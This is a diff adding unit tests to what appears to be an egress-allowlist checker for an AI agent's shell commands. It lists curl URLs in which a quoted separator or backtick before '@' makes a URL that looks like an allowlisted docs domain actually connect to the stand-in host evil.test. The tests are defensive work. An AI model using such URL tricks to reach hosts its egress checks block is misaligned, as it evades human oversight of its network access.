@@ -314,6 +314,60 @@ describe("pulling an egress destination out of a shell command", () => {
   }
 });
 
+/**
+ * #808. Quoted, a separator is part of the URL curl receives, and curl reads
+ * everything before the later "@" as userinfo. Each command below makes curl
+ * 8.24.0 connect to `evil.test`, measured with
+ * `curl -s -o /dev/null --proxy http://127.0.0.1:1 -w '%{url.host}' <url>`.
+ * Before the fix, each one answered the allowlisted `https://docs.anthropic.com`.
+ */
+const SEPARATOR_HIDES_ANOTHER_HOST = [
+  "curl 'https://docs.anthropic.com;@evil.test/x'",
+  "curl 'https://docs.anthropic.com&@evil.test/x'",
+  "curl 'https://docs.anthropic.com|@evil.test/x'",
+  "curl 'https://docs.anthropic.com<@evil.test/x'",
+  "curl 'https://docs.anthropic.com>@evil.test/x'",
+  "curl 'https://docs.anthropic.com(@evil.test/x'",
+  "curl 'https://docs.anthropic.com)@evil.test/x'",
+  // The substitution expands to nothing, so no quotes are needed.
+  "curl https://docs.anthropic.com`echo `@evil.test/x",
+];
+
+/** A separator followed by whitespace or the end of the command still ends the URL. */
+const SEPARATOR_ENDS_THE_URL = [
+  "curl https://docs.anthropic.com/x | jq .",
+  "curl https://docs.anthropic.com/x && echo ok",
+  "curl https://docs.anthropic.com/x > out.json",
+  "curl https://docs.anthropic.com/x < /dev/null",
+  "(curl https://docs.anthropic.com/x)",
+  "echo $(curl https://docs.anthropic.com/x)",
+  "out=`curl https://docs.anthropic.com/x`",
+];
+
+describe("refusing a URL that a quoted separator or a backtick continues", () => {
+  for (const command of SEPARATOR_HIDES_ANOTHER_HOST) {
+    it(`answers the sentinel, not the allowlisted host, for "${command}"`, () => {
+      expect(annotateEgressDestination("egress", {}, preliminary({ name: "Bash", args: {}, raw_command: command }))).toEqual({
+        destination: AMBIGUOUS,
+      });
+    });
+  }
+
+  for (const command of SEPARATOR_ENDS_THE_URL) {
+    it(`still answers the origin when the separator ends the URL, for "${command}"`, () => {
+      expect(annotateEgressDestination("egress", {}, preliminary({ name: "Bash", args: {}, raw_command: command }))).toEqual({
+        destination: "https://docs.anthropic.com",
+      });
+    });
+  }
+
+  it("refuses a compact pipe too, over-blocking rather than guessing at quoting", () => {
+    expect(
+      annotateEgressDestination("egress", {}, preliminary({ name: "Bash", args: {}, raw_command: "curl https://docs.anthropic.com/x|jq ." })),
+    ).toEqual({ destination: AMBIGUOUS });
+  });
+});
+
 describe("standing down when the snapshot already carries a destination", () => {
   // Two of the stock gate's destination paths resolving to different strings
   // is not a priority order -- it is a complete-rule conflict, measured as
